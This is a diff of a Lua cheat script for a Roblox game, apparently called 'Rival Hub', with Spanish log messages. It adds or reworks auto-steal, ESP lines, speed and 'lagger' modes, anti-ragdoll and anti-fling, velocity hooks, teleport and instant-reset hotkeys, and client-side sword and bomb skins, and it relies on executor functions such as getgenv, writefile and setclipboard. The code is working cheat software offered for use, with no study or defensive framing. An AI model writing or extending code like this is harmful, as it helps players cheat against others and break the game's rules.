     if CONFIG.AUTO_STEAL_ENABLED and setInstaGrab then setInstaGrab(true); pcall(startAutoSteal) end
+    if autoBatEnabled then autoBatEnabled = false; enableAutoBat() end
 
     if medusaCounterEnabled then
         if setMedusaVisual then setMedusaVisual(true) end
@@ -7421,16 +12109,14 @@ function updateUIFromLoaded()
         setBatCounterVisual(true)
         startBatCounter()
     end
+    if batCounterV2Enabled and setBatCounterV2Visual then
+        setBatCounterV2Visual(true)
+        startBatCounterV2()
+    end
     if unwalkEnabled and setUnwalkVisual then
         setUnwalkVisual(true)
-        hubSpawn(function() task.wait(0.5); startUnwalk() end)
+        task.spawn(function() task.wait(0.5); startUnwalk() end)
     end
-    if potatoGraphicsEnabled then
-        enablePotatoGraphics()
-    else
-        disablePotatoGraphics()
-    end
-    if setPotatoVisual then setPotatoVisual(potatoGraphicsEnabled) end
     if antiLagEnabled then
         if setAntiLagVisual then setAntiLagVisual(true) end
         enableAntiLag()
@@ -7445,13 +12131,6 @@ function updateUIFromLoaded()
         toggleESP(false)
         if setESPVIsual then setESPVIsual(false) end
     end
-    if espBoxEnabled then
-        if setESPBoxVisual then setESPBoxVisual(true) end
-        startESPBox()
-    else
-        if setESPBoxVisual then setESPBoxVisual(false) end
-        stopESPBox()
-    end
     if espLineEnabled then
         if setESPLineVisual then setESPLineVisual(true) end
         startESPLine()
@@ -7459,18 +12138,20 @@ function updateUIFromLoaded()
         if setESPLineVisual then setESPLineVisual(false) end
         stopESPLine()
     end
-    if shinyModeEnabled then
-        startORSShiny()
+
+    if vividGraphicsEnabled then
+        enableVividGraphics()
+        if setVividVisual then setVividVisual(true) end
     else
-        stopORSShiny()
+        disableVividGraphics()
+        if setVividVisual then setVividVisual(false) end
     end
-    if setShinyVisual then setShinyVisual(shinyModeEnabled) end
-    if fovToggleSetter then
-        fovToggleSetter(fovEnabled)
-    elseif fovEnabled then
-        enableFov()
+
+    if stretchEnabled then
+        enableStretch()
+        if _G.stretchToggleSetter then _G.stretchToggleSetter(true) end
     else
-        disableFov()
+        if _G.stretchToggleSetter then _G.stretchToggleSetter(false) end
     end
 
     if mobSetAutoBat then mobSetAutoBat(autoBatEnabled) end
@@ -7479,6 +12160,7 @@ function updateUIFromLoaded()
     if mobSetCarry then mobSetCarry(speedMode) end
     if mobSetLagger1 then mobSetLagger1(laggerToggled) end
     if mobSetLagger2 then mobSetLagger2(laggerCarryToggled) end
+    if mobSetBatV2 then mobSetBatV2(_G.__RivalHubIsBatV2 and _G.__RivalHubIsBatV2() or false) end
 
     if bodyLockEnabled and bodyLockSetVisual then
         if _blSuppressCount == 0 then
@@ -7493,13 +12175,26 @@ function updateUIFromLoaded()
     startEnemySpeed()
 
     toggleLockUI(uiLocked)
-    pcall(applyCosmetic)
 
+    pcall(function() applyOutfitByIndex(currentOutfitIndex) end)
+    if outfitSelectorLabel and OUTFITS[currentOutfitIndex] then
+        outfitSelectorLabel.Text = OUTFITS[currentOutfitIndex].label
+    end
 end
 
-local function initializeORSUI()
-local function _bootSection(_, fn)
-    return (pcall(fn))
+local _bootErrors = {}
+
+local function _bootSection(name, fn)
+    print("[Rival Hub Boot] Iniciando:", name)
+    local ok, err = pcall(fn)
+    if not ok then
+        print("[Rival Hub Boot] FALLÓ:", name, tostring(err))
+        table.insert(_bootErrors, {name = name, err = tostring(err)})
+        warn("[Rival Hub Boot] Error en '" .. name .. "': " .. tostring(err))
+    else
+        print("[Rival Hub Boot] OK:", name)
+    end
+    return ok
 end
 
 _bootSection("buildGui", function()
@@ -7511,16 +12206,36 @@ if gui and main then
         if loadAllSettings() then
             updateUIFromLoaded()
         end
+        -- Force movement speed on execute: NS by default, CS only if Carry was left on
+        pcall(function()
+            if MVPVenixCarry then
+                MVPVenixCarry.normalSpeed = NS
+                MVPVenixCarry.carrySpeed = CS
+                MVPVenixCarry.speedToggled = speedMode == true
+                if not speedMode then
+                    if laggerCarryToggled then
+                        MVPVenixCarry:setLaggerMode(2)
+                    elseif laggerToggled then
+                        MVPVenixCarry:setLaggerMode(1)
+                    else
+                        MVPVenixCarry:setLaggerMode(0)
+                    end
+                else
+                    MVPVenixCarry:setLaggerMode(0)
+                end
+            end
+            if refreshSpeedModeLabel then refreshSpeedModeLabel() end
+            if mobSetCarry then mobSetCarry(speedMode == true) end
+            if mobSetLagger1 then mobSetLagger1(laggerToggled == true) end
+            if mobSetLagger2 then mobSetLagger2(laggerCarryToggled == true) end
+            if _G.__RivalHubApplySpeedNow then _G.__RivalHubApplySpeedNow() end
+            if _G.__RivalHubRefreshSpeedEngine then _G.__RivalHubRefreshSpeedEngine() end
+        end)
     end)
-    _bootSection("pcUIScale", function() ORS_applyPCScale() end)
 
     _bootSection("createMobilePanel", function()
         MobilePanel = createMobilePanel()
-        orsApplyButtonType()
-        orsApplyButtonArtwork()
-        orsApplyMobileButtons()
     end)
-
 
     if hideButtonsEnabled then
         _bootSection("applyHideButtons", function()
@@ -7529,37 +12244,159 @@ if gui and main then
         end)
     end
 
+    _bootSection("localizeRivalHubInterface", function()
+        if gui then localizeRivalHubInterface(gui) end
+        if MobilePanel then localizeRivalHubInterface(MobilePanel) end
+    end)
+
+    _bootComplete = true
+    -- Persist whatever was loaded/restored so the next execute keeps positions
+    task.defer(function()
+        task.wait(0.4)
+        pcall(saveAllSettings, true)
+        print("[Nine Duels] Config lista. Archivo:", CONFIG_FILE)
+    end)
+
     if LP.Character then
-        hubSpawn(function()
+        task.spawn(function()
             task.wait(0.1)
             if waitForCharReady(LP.Character, 5) then
+                pcall(function() captureOriginalAppearance(LP.Character) end)
                 pcall(function() setupMovementAndIndicators(LP.Character) end)
-                pcall(applyCosmetic, LP.Character)
-                if currentAnimPack ~= "OFF" then
+                if currentAnimPack ~= "Off" then
                     pcall(function() startAnimPack(currentAnimPack) end)
                 end
+                pcall(function() applyOutfitByIndex(currentOutfitIndex) end)
             end
         end)
     end
+
+    if #_bootErrors > 0 then
+        task.defer(function()
+            pcall(function()
+                local env = (getgenv and getgenv()) or _G
+                local writeFn = env.writefile or (syn and syn.writefile)
+                if type(writeFn) == "function" then
+                    local log = "[Rival Hub Boot Errors] " .. os.date("%Y-%m-%d %H:%M:%S") .. "\n"
+                    for _, e in ipairs(_bootErrors) do
+                        log = log .. e.name .. ": " .. e.err .. "\n"
+                    end
+                    pcall(writeFn, "RivalHub_boot_errors.txt", log)
+                    warn("[Rival Hub] Errores escritos a RivalHub_boot_errors.txt")
+                end
+            end)
+        end)
+
+        task.defer(function()
+            pcall(function()
+                local errGui = Instance.new("ScreenGui")
+                errGui.Name = "RivalHubBootErrors"
+                errGui.ResetOnSpawn = false
+                errGui.DisplayOrder = 999
+                local okCg, cg = pcall(function() return game:GetService("CoreGui") end)
+                if okCg and cg then
+                    pcall(function() errGui.Parent = cg end)
+                end
+                if not errGui.Parent then errGui.Parent = LP:WaitForChild("PlayerGui") end
+
+                local frame = Instance.new("Frame", errGui)
+                frame.Size = UDim2.new(0, 460, 0, 60 + #_bootErrors * 22)
+                frame.Position = UDim2.new(0, 10, 1, -80 - #_bootErrors * 22)
+                frame.BackgroundColor3 = Color3.fromRGB(40, 10, 15)
+                frame.BorderSizePixel = 0
+                Instance.new("UICorner", frame).CornerRadius = UDim.new(0, 0)
+                local stroke = Instance.new("UIStroke", frame)
+                stroke.Color = Color3.fromRGB(255, 80, 90)
+                stroke.Thickness = 1.5
+
+                local title = Instance.new("TextLabel", frame)
+                title.Size = UDim2.new(1, -20, 0, 24)
+                title.Position = UDim2.new(0, 10, 0, 8)
+                title.BackgroundTransparency = 1
+                title.Text = "⚠ MVP: " .. #_bootErrors .. " sección(es) fallaron"
+                title.TextColor3 = Color3.fromRGB(255, 100, 110)
+                title.Font = Enum.Font.GothamBold
+                title.TextSize = 13
+                title.TextXAlignment = Enum.TextXAlignment.Left
+
+                for i, e in ipairs(_bootErrors) do
+                    local lbl = Instance.new("TextLabel", frame)
+                    lbl.Size = UDim2.new(1, -20, 0, 18)
+                    lbl.Position = UDim2.new(0, 10, 0, 34 + (i - 1) * 20)
+                    lbl.BackgroundTransparency = 1
+                    lbl.Text = "• " .. e.name .. ": " .. e.err:sub(1, 110)
+                    lbl.TextColor3 = Color3.fromRGB(255, 180, 180)
+                    lbl.Font = Enum.Font.Code
+                    lbl.TextSize = 10
+                    lbl.TextXAlignment = Enum.TextXAlignment.Left
+                    lbl.TextTruncate = Enum.TextTruncate.AtEnd
+                end
+
+                local copyBtn = Instance.new("TextButton", frame)
+                copyBtn.Size = UDim2.new(0, 100, 0, 22)
+                copyBtn.Position = UDim2.new(0, 10, 1, -30)
+                copyBtn.BackgroundColor3 = Color3.fromRGB(80, 20, 30)
+                copyBtn.Text = "COPIAR LOG"
+                copyBtn.TextColor3 = Color3.fromRGB(255, 200, 200)
+                copyBtn.Font = Enum.Font.GothamBold
+                copyBtn.TextSize = 11
+                copyBtn.BorderSizePixel = 0
+                Instance.new("UICorner", copyBtn).CornerRadius = UDim.new(0, 0)
+                copyBtn.MouseButton1Click:Connect(function()
+                    local buf = ""
+                    for _, e in ipairs(_bootErrors) do
+                        buf = buf .. e.name .. ": " .. e.err .. "\n"
+                    end
+                    pcall(function()
+                        if setclipboard then setclipboard(buf) end
+                    end)
+                    copyBtn.Text = "¡COPIADO!"
+                    task.delay(1.2, function() copyBtn.Text = "COPIAR LOG" end)
+                end)
+
+                local closeBtn = Instance.new("TextButton", frame)
+                closeBtn.Size = UDim2.new(0, 60, 0, 22)
+                closeBtn.Position = UDim2.new(1, -70, 1, -30)
+                closeBtn.BackgroundColor3 = Color3.fromRGB(80, 20, 30)
+                closeBtn.Text = "CERRAR"
+                closeBtn.TextColor3 = Color3.fromRGB(255, 200, 200)
+                closeBtn.Font = Enum.Font.GothamBold
+                closeBtn.TextSize = 11
+                closeBtn.BorderSizePixel = 0
+                Instance.new("UICorner", closeBtn).CornerRadius = UDim.new(0, 0)
+                closeBtn.MouseButton1Click:Connect(function()
+                    pcall(function() errGui:Destroy() end)
+                end)
+
+                task.delay(60, function()
+                    pcall(function() errGui:Destroy() end)
+                end)
+            end)
+        end)
+    end
+else
+    warn("[Rival Hub Boot] Fatal: buildGui falló. El script no puede continuar.")
 end
 
 if LP and LP.CharacterAdded then
     pcall(function()
         local _respawnQueue = 0
-        hubConnect(LP.CharacterAdded, function(char)
+        LP.CharacterAdded:Connect(function(char)
             pcall(function()
                 _respawnQueue = _respawnQueue + 1
                 local myId = _respawnQueue
 
-                if stealConnection then stealConnection:Disconnect(); stealConnection = nil end
-                resetAutoStealState()
-                if updateProgressBarVisibility then updateProgressBarVisibility() end
+                local resumeSteal = CONFIG.AUTO_STEAL_ENABLED
+                stopAutoSteal()
+                CONFIG.AUTO_STEAL_ENABLED = resumeSteal
                 if stopAutoLeft then stopAutoLeft() end
                 if stopAutoRight then stopAutoRight() end
-                if pauseBatCounter then pauseBatCounter() end
+                if stopBatCounter then stopBatCounter() end
+                if stopBatCounterV2 then stopBatCounterV2() end
                 if stopMedusaCounter then stopMedusaCounter() end
                 if stopUnwalk then stopUnwalk() end
                 if stopDropBrainrot then stopDropBrainrot() end
+                local resumeBypass = autoBatEnabled
                 if autoBatEnabled and disableAutoBat then disableAutoBat() end
                 if bodyLockEnabled and stopBodyLock then stopBodyLock() end
 
@@ -7570,8 +12407,21 @@ if LP and LP.CharacterAdded then
                     task.wait(0.05)
                 end
 
+                _hookedVelParts = {}
+                local _hrpRespawn = _setupVelChecked(char)
+                _hookVelHRP(_hrpRespawn)
+
+                if not _originalAppearance then task.defer(function() captureOriginalAppearance(char) end) end
                 if setupMovementAndIndicators then setupMovementAndIndicators(char) end
-                if antiRagdollMode == "on" then startAntiRagdoll() end
+                if resumeBypass then enableAutoBat() end
+                if antiRagdollMode == "v1" then
+                    AntiRagdollV1.start()
+                elseif antiRagdollMode == "v2" then
+                    startAntiRagdollV2()
+                end
+                if antiBatEnabled then startAntiBat() end
+                if antiFlingEnabled then startAntiFling() end
+                if AntiDieModule.enabled then task.defer(function() activateOnCharacter(char) end) end
                 if CONFIG.AUTO_STEAL_ENABLED then pcall(startAutoSteal) end
                 if bodyLockEnabled and _blSuppressCount == 0 then startBodyLock() end
 
@@ -7584,13 +12434,17 @@ if LP and LP.CharacterAdded then
                 end
 
                 if batCounterEnabled then startBatCounter() end
+                if batCounterV2Enabled then startBatCounterV2() end
                 if unwalkEnabled then startUnwalk() end
-                if currentAnimPack ~= "OFF" then task.wait(0.3); startAnimPack(currentAnimPack) end
+                if currentAnimPack ~= "Off" then task.wait(0.3); startAnimPack(currentAnimPack) end
 
                 updateProgressBarVisibility()
                 refreshSpeedModeLabel()
-                task.delay(0.5, function() pcall(applyCosmetic, char) end)
 
+                pcall(function() applyOutfitByIndex(currentOutfitIndex) end)
+                if outfitSelectorLabel and OUTFITS[currentOutfitIndex] then
+                    outfitSelectorLabel.Text = OUTFITS[currentOutfitIndex].label
+                end
             end)
         end)
     end)
@@ -7599,7 +12453,7 @@ end
 local lastLaggerToggle = 0
 local LAGGER_COOLDOWN = 0.3
 
-hubConnect(UIS.InputBegan, function(input, gpe)
+UIS.InputBegan:Connect(function(input, gpe)
     if _anyKeyListening then return end
     if input.UserInputType == Enum.UserInputType.Keyboard then
         if gpe or UIS:GetFocusedTextBox() then return end
@@ -7626,19 +12480,11 @@ hubConnect(UIS.InputBegan, function(input, gpe)
         end
         return
     end
-    if kbMatch(KB.TPFloor, kc) then
-        doTpDown()
-        if tpDownSetVisual then
-            tpDownSetVisual(true)
-            task.delay(0.35, function() if tpDownSetVisual then tpDownSetVisual(false) end end)
-        end
-        return
-    end
-    if kbMatch(KB.InstaReset, kc) then
-        if triggerInstaReset then triggerInstaReset() end
-        if instaResetSetVisual then
-            instaResetSetVisual(true)
-            task.delay(0.35, function() if instaResetSetVisual then instaResetSetVisual(false) end end)
+    if kbMatch(KB.TPFloor, kc) then doTpDown(); return end
+    if kbMatch(KB.InstantReset, kc) then instantReset(); return end
+    if kbMatch(KB.Float, kc) then
+        if _G.__RivalHubFloatToggle then
+            pcall(_G.__RivalHubFloatToggle)
         end
         return
     end
@@ -7647,7 +12493,6 @@ hubConnect(UIS.InputBegan, function(input, gpe)
         if autoLeftEnabled then startAutoLeft() else stopAutoLeft() end
         if autoLeftSetVisual then autoLeftSetVisual(autoLeftEnabled) end
         if mobSetAutoLeft then mobSetAutoLeft(autoLeftEnabled) end
-        saveAllSettings()
         return
     end
     if kbMatch(KB.AutoRight, kc) then
@@ -7655,7 +12500,6 @@ hubConnect(UIS.InputBegan, function(input, gpe)
         if autoRightEnabled then startAutoRight() else stopAutoRight() end
         if autoRightSetVisual then autoRightSetVisual(autoRightEnabled) end
         if mobSetAutoRight then mobSetAutoRight(autoRightEnabled) end
-        saveAllSettings()
         return
     end
     if kbMatch(KB.AutoBat, kc) then
@@ -7668,27 +12512,478 @@ hubConnect(UIS.InputBegan, function(input, gpe)
             if autoBatSetVisual then autoBatSetVisual(false) end
             if mobSetAutoBat then mobSetAutoBat(false) end
         end
-        saveAllSettings()
+        return
+    end
+    if kbMatch(KB.BatV2, kc) then
+        if _G.__RivalHubIsBatV2 and _G.__RivalHubIsBatV2() then
+            if _G.__RivalHubStopBatV2 then pcall(_G.__RivalHubStopBatV2) end
+            if mobSetBatV2 then mobSetBatV2(false) end
+        else
+            if _G.__RivalHubStartBatV2 then pcall(_G.__RivalHubStartBatV2) end
+            if mobSetBatV2 then mobSetBatV2(true) end
+        end
+        return
+    end
+    if kbMatch(KB.GuiHide, kc) then
+        if main then
+            if main.Visible then hideGui() else showGui() end
+        end
         return
     end
 end)
 
-pcall(function()
-    hubConnect(Players.PlayerRemoving, function(plr)
-        if plr == LP then pcall(saveAllSettings, true) end
-    end)
-end)
-end
-
-local _orsUIStarted = false
-local function startORSUI()
-    if _orsUIStarted then return end
-    _orsUIStarted = true
-    if not pcall(initializeORSUI) then
-        _orsUIStarted = false
+do 
+    local function isHoldingBrainrot()
+        local char = LP and LP.Character
+        if not char then return false end
+        local hum = char:FindFirstChildOfClass("Humanoid")
+        if hum and tonumber(hum.WalkSpeed) and hum.WalkSpeed < 25 then return true end
+        for _, child in ipairs(char:GetChildren()) do
+            local name = tostring(child.Name or ""):lower()
+            if (child:IsA("Tool") or child:IsA("Model")) and
+               (name:find("brainrot", 1, true) or name:find("animal", 1, true) or
+                name:find("carry", 1, true) or name:find("grab", 1, true) or
+                name:find("steal", 1, true) or name:find("hold", 1, true)) then
+                return true
+            end
+        end
+        return false
     end
+
 end
 
-task.defer(function()
-    startORSUI()
-end)
+do
+    local SwordPlayers = game:GetService("Players")
+    local SwordLP = SwordPlayers.LocalPlayer
+
+    local KATANA_MESH = "rbxassetid://13528902482"
+    local KATANA_TEXTURE = "rbxassetid://13528902373"
+
+    local function isBatTool(tool)
+        if not tool or not tool:IsA("Tool") then return false end
+        local name = tool.Name:lower()
+        return name:find("bat", 1, true) ~= nil or name:find("slap", 1, true) ~= nil
+    end
+
+    local function applySwordVisual(tool)
+        if not isBatTool(tool) then return end
+        local handle = tool:FindFirstChild("Handle")
+        if not handle then return end
+
+        local oldReplica = handle:FindFirstChild("ShelSwordReplica")
+        if oldReplica then oldReplica:Destroy() end
+
+        local model = Instance.new("Model")
+        model.Name = "ShelSwordReplica"
+
+        local part = Instance.new("Part")
+        part.Name = "SwordPart"
+        part.Size = Vector3.new(1, 1, 1)
+        part.Transparency = 0
+        part.CanCollide = false
+        part.CanTouch = false
+        part.CanQuery = false
+        part.Massless = true
+        part.Anchored = false
+        part.Parent = model
+
+        local mesh = Instance.new("SpecialMesh")
+        mesh.MeshType = Enum.MeshType.FileMesh
+        mesh.MeshId = KATANA_MESH
+        
+        mesh.TextureId = ""
+        mesh.Scale = Vector3.new(1.4, 1.4, 1.4)
+        mesh.Parent = part
+
+        local ORANGE = Color3.fromRGB(255, 140, 0)
+        part.Material = Enum.Material.Neon
+        part.Color = ORANGE
+        part.Reflectance = 0.15
+        mesh.VertexColor = Vector3.new(1, 0.55, 0)
+
+        local glow = Instance.new("PointLight")
+        glow.Name = "ShelSwordGlow"
+        glow.Brightness = 4
+        glow.Range = 14
+        glow.Color = ORANGE
+        glow.Parent = part
+
+        model.PrimaryPart = part
+        model.Parent = handle
+        part.CFrame = handle.CFrame * (
+            CFrame.new(0, 0.6, 0)
+            * CFrame.Angles(math.rad(270), math.rad(180), math.rad(180))
+        )
+
+        local weld = Instance.new("WeldConstraint")
+        weld.Part0 = handle
+        weld.Part1 = part
+        weld.Parent = part
+
+        pcall(function() handle.Transparency = 1 end)
+    end
+
+    local function watchContainer(container)
+        if not container then return end
+
+        for _, child in ipairs(container:GetChildren()) do
+            if isBatTool(child) then
+                task.defer(applySwordVisual, child)
+            end
+        end
+
+        if not container:GetAttribute("ShelSwordVisualWatch") then
+            container:SetAttribute("ShelSwordVisualWatch", true)
+            container.ChildAdded:Connect(function(child)
+                if not isBatTool(child) then return end
+                task.wait()
+                applySwordVisual(child)
+            end)
+        end
+    end
+
+    local function scanSwordTools()
+        watchContainer(SwordLP:FindFirstChildOfClass("Backpack"))
+        watchContainer(SwordLP.Character)
+    end
+
+    scanSwordTools()
+
+    SwordLP.ChildAdded:Connect(function(child)
+        if child:IsA("Backpack") then
+            watchContainer(child)
+        end
+    end)
+
+    SwordLP.CharacterAdded:Connect(function(character)
+        task.wait(0.5)
+        watchContainer(character)
+        scanSwordTools()
+    end)
+
+    task.spawn(function()
+        while task.wait(1) do
+            scanSwordTools()
+        end
+    end)
+
+    _G.ShelSwordVisual = {
+        apply = scanSwordTools,
+        mesh = KATANA_MESH,
+        texture = KATANA_TEXTURE,
+        rainbow = true,
+    }
+end
+
+do
+    local SoundPlayers = game:GetService("Players")
+    local SoundLP = SoundPlayers.LocalPlayer
+    local SWORD_SOUND = "rbxassetid://5713085119"
+    local hookedTools = setmetatable({}, {__mode = "k"})
+    local customSounds = setmetatable({}, {__mode = "k"})
+
+    local function isSwordTool(tool)
+        if not tool or not tool:IsA("Tool") then return false end
+        local name = tool.Name:lower()
+        return name:find("bat", 1, true) ~= nil or name:find("slap", 1, true) ~= nil
+            or name:find("sword", 1, true) ~= nil or name:find("knife", 1, true) ~= nil
+            or name:find("espada", 1, true) ~= nil
+    end
+
+    local function makeCustomSound(parent)
+        local old = customSounds[parent]
+        if old and old.Parent then
+            old.SoundId = SWORD_SOUND
+            return old
+        end
+        local sound = Instance.new("Sound")
+        sound.Name = "ShelCustomToolSound"
+        sound.SoundId = SWORD_SOUND
+        sound.Volume = 1
+        sound.Looped = false
+        sound.Parent = parent
+        customSounds[parent] = sound
+        return sound
+    end
+
+    local function playCustomSound(parent)
+        if not parent or not parent.Parent then return end
+        local sound = makeCustomSound(parent)
+        pcall(function()
+            sound:Stop()
+            sound.TimePosition = 0.2
+            sound.Volume = 1
+            sound:Play()
+        end)
+    end
+
+    local function hookTool(tool)
+        if not isSwordTool(tool) or hookedTools[tool] then return end
+        hookedTools[tool] = true
+        local hookedSounds = setmetatable({}, {__mode = "k"})
+
+        local function hookSound(sound)
+            if not sound:IsA("Sound") or sound.Name == "ShelCustomToolSound" or hookedSounds[sound] then return end
+            hookedSounds[sound] = true
+            local triggering = false
+            local function trigger()
+                if triggering or not sound.Parent then return end
+                if sound.Playing or sound.TimePosition > 0 then
+                    triggering = true
+                    pcall(function()
+                        sound.Volume = 0
+                        sound:Stop()
+                    end)
+                    playCustomSound(sound.Parent)
+                    triggering = false
+                end
+            end
+            sound:GetPropertyChangedSignal("Playing"):Connect(trigger)
+            sound:GetPropertyChangedSignal("TimePosition"):Connect(trigger)
+        end
+
+        for _, descendant in ipairs(tool:GetDescendants()) do
+            hookSound(descendant)
+        end
+        tool.DescendantAdded:Connect(hookSound)
+    end
+
+    local function watchContainer(container)
+        if not container then return end
+        for _, child in ipairs(container:GetChildren()) do
+            if child:IsA("Tool") then task.defer(hookTool, child) end
+        end
+        if not container:GetAttribute("ShelToolSoundWatch") then
+            container:SetAttribute("ShelToolSoundWatch", true)
+            container.ChildAdded:Connect(function(child)
+                if not child:IsA("Tool") then return end
+                task.wait()
+                hookTool(child)
+            end)
+        end
+    end
+
+    local function scanSoundTools()
+        watchContainer(SoundLP:FindFirstChildOfClass("Backpack"))
+        watchContainer(SoundLP.Character)
+    end
+
+    scanSoundTools()
+    SoundLP.ChildAdded:Connect(function(child)
+        if child:IsA("Backpack") then watchContainer(child) end
+    end)
+    SoundLP.CharacterAdded:Connect(function(character)
+        task.wait(0.5)
+        watchContainer(character)
+        scanSoundTools()
+    end)
+    task.spawn(function()
+        while task.wait(1) do scanSoundTools() end
+    end)
+
+    _G.ShelSwordSound = {
+        apply = scanSoundTools,
+        SwordSound = SWORD_SOUND,
+    }
+end
+
+do
+    local BombPlayers = game:GetService("Players")
+    local BombLP = BombPlayers.LocalPlayer
+    local BOMB_SOUND = "rbxassetid://138186576"
+    local bombHooked = setmetatable({}, {__mode = "k"})
+
+    local function isBombTool(obj)
+        if not obj or not obj:IsA("Tool") then return false end
+        local n = obj.Name:lower()
+        return n:find("medusa", 1, true) ~= nil or n:find("head", 1, true) ~= nil
+            or n:find("stone", 1, true) ~= nil
+    end
+
+    local function hookBombTool(tool)
+        if not isBombTool(tool) or bombHooked[tool] then return end
+        bombHooked[tool] = true
+
+        local function muteOriginal(obj)
+            if not obj:IsA("Sound") or obj.Name == "ShelBombSound" then return end
+            pcall(function()
+                obj.Volume = 0
+                obj:Stop()
+            end)
+            obj:GetPropertyChangedSignal("Volume"):Connect(function()
+                if obj.Parent and obj.Volume ~= 0 then obj.Volume = 0 end
+            end)
+        end
+        for _, obj in ipairs(tool:GetDescendants()) do
+            muteOriginal(obj)
+        end
+        tool.DescendantAdded:Connect(muteOriginal)
+
+        local handle = tool:FindFirstChild("Handle") or tool:FindFirstChildWhichIsA("BasePart", true)
+        local bombSound = Instance.new("Sound")
+        bombSound.Name = "ShelBombSound"
+        bombSound.SoundId = BOMB_SOUND
+        bombSound.Volume = 1.0
+        bombSound.PlaybackSpeed = 0.95
+        bombSound.Looped = false
+        bombSound.RollOffMaxDistance = 85
+        bombSound.RollOffMinDistance = 8
+        bombSound.Parent = handle or tool
+
+        tool.Activated:Connect(function()
+            pcall(function()
+                if bombSound.IsPlaying then bombSound:Stop() end
+                bombSound.TimePosition = 0
+                bombSound:Play()
+            end)
+        end)
+    end
+
+    local function watchBombContainer(container)
+        if not container then return end
+        for _, child in ipairs(container:GetChildren()) do
+            if child:IsA("Tool") then task.defer(hookBombTool, child) end
+        end
+        if not container:GetAttribute("ShelBombSoundWatch") then
+            container:SetAttribute("ShelBombSoundWatch", true)
+            container.ChildAdded:Connect(function(child)
+                if not child:IsA("Tool") then return end
+                task.wait()
+                hookBombTool(child)
+            end)
+        end
+    end
+
+    local function scanBombTools()
+        watchBombContainer(BombLP:FindFirstChildOfClass("Backpack"))
+        watchBombContainer(BombLP.Character)
+    end
+
+    scanBombTools()
+    BombLP.ChildAdded:Connect(function(child)
+        if child:IsA("Backpack") then watchBombContainer(child) end
+    end)
+    BombLP.CharacterAdded:Connect(function(character)
+        task.wait(0.5)
+        watchBombContainer(character)
+        scanBombTools()
+    end)
+    task.spawn(function()
+        while task.wait(1) do scanBombTools() end
+    end)
+
+    _G.ShelBombSound = {
+        apply = scanBombTools,
+        BombSound = BOMB_SOUND,
+    }
+end
+
+do
+    local SkinPlayers = game:GetService("Players")
+    local SkinLP = SkinPlayers.LocalPlayer
+
+    local function isMedusaSkinTool(obj)
+        if not obj or not obj:IsA("Tool") then return false end
+        local n = obj.Name:lower()
+        return n:find("medusa", 1, true) ~= nil or n:find("head", 1, true) ~= nil
+            or n:find("stone", 1, true) ~= nil
+    end
+
+    local function applyMedusaSkin(tool)
+        if not isMedusaSkinTool(tool) then return end
+        if tool:GetAttribute("ShelMedusaBombSkin") then return end
+        local handle = tool:FindFirstChild("Handle") or tool:FindFirstChildWhichIsA("BasePart", true)
+        if not handle or not handle:IsA("BasePart") then return end
+        tool:SetAttribute("ShelMedusaBombSkin", true)
+
+        for _, obj in ipairs(tool:GetDescendants()) do
+            if obj:IsA("BasePart") then
+                obj.LocalTransparencyModifier = 1
+            elseif obj:IsA("Sound") and obj.Name ~= "ShelBombSound" then
+                obj.Volume = 0
+                obj:Stop()
+            end
+        end
+
+        local bomb = Instance.new("Folder")
+        bomb.Name = "ShelMedusaBombSkin"
+        bomb.Parent = tool
+
+        local function block(name, size, color, offset, shape, material)
+            local part = Instance.new("Part")
+            part.Name = name
+            part.Size = size
+            part.Shape = shape or Enum.PartType.Block
+            part.Color = color
+            part.Material = material or Enum.Material.SmoothPlastic
+            part.CFrame = handle.CFrame * offset
+            part.CanCollide = false
+            part.CanTouch = false
+            part.CanQuery = false
+            part.CastShadow = false
+            part.Massless = true
+            part.Anchored = false
+            part.Parent = bomb
+            local weld = Instance.new("WeldConstraint")
+            weld.Part0 = handle
+            weld.Part1 = part
+            weld.Parent = part
+            return part
+        end
+
+        local black = Color3.fromRGB(12, 12, 15)
+        local darkRed = Color3.fromRGB(95, 8, 12)
+        local red = Color3.fromRGB(225, 25, 32)
+        local fuse = Color3.fromRGB(255, 150, 35)
+        block("BombBody", Vector3.new(1.25, 1.25, 1.25), black, CFrame.new(0, 0, 0), Enum.PartType.Ball)
+        block("BombBand", Vector3.new(1.32, 0.18, 1.32), darkRed, CFrame.new(0, 0.02, 0))
+        block("BombCore", Vector3.new(0.72, 0.72, 0.72), red, CFrame.new(0, 0, -0.57), Enum.PartType.Ball, Enum.Material.Neon)
+        block("BombCap", Vector3.new(0.42, 0.22, 0.42), darkRed, CFrame.new(0, 0.73, 0))
+        block("BombFuse", Vector3.new(0.14, 0.48, 0.14), fuse, CFrame.new(0, 1.03, 0), Enum.PartType.Cylinder, Enum.Material.Neon)
+        block("BombSpark", Vector3.new(0.24, 0.24, 0.24), Color3.fromRGB(255, 235, 100), CFrame.new(0, 1.34, 0), Enum.PartType.Ball, Enum.Material.Neon)
+
+        tool.DescendantAdded:Connect(function(obj)
+            if obj:IsDescendantOf(bomb) then return end
+            if obj:IsA("BasePart") then
+                obj.LocalTransparencyModifier = 1
+            end
+        end)
+    end
+
+    local function watchSkinContainer(container)
+        if not container then return end
+        for _, child in ipairs(container:GetChildren()) do
+            if child:IsA("Tool") then task.defer(applyMedusaSkin, child) end
+        end
+        if not container:GetAttribute("ShelMedusaSkinWatch") then
+            container:SetAttribute("ShelMedusaSkinWatch", true)
+            container.ChildAdded:Connect(function(child)
+                if not child:IsA("Tool") then return end
+                task.wait()
+                applyMedusaSkin(child)
+            end)
+        end
+    end
+
+    local function scanSkinTools()
+        watchSkinContainer(SkinLP:FindFirstChildOfClass("Backpack"))
+        watchSkinContainer(SkinLP.Character)
+    end
+
+    scanSkinTools()
+    SkinLP.ChildAdded:Connect(function(child)
+        if child:IsA("Backpack") then watchSkinContainer(child) end
+    end)
+    SkinLP.CharacterAdded:Connect(function(character)
+        task.wait(0.5)
+        watchSkinContainer(character)
+        scanSkinTools()
+    end)
+    task.spawn(function()
+        while task.wait(1) do scanSkinTools() end
+    end)
+
+    _G.ShelMedusaSkin = {
+        apply = scanSkinTools,
+    }
+end
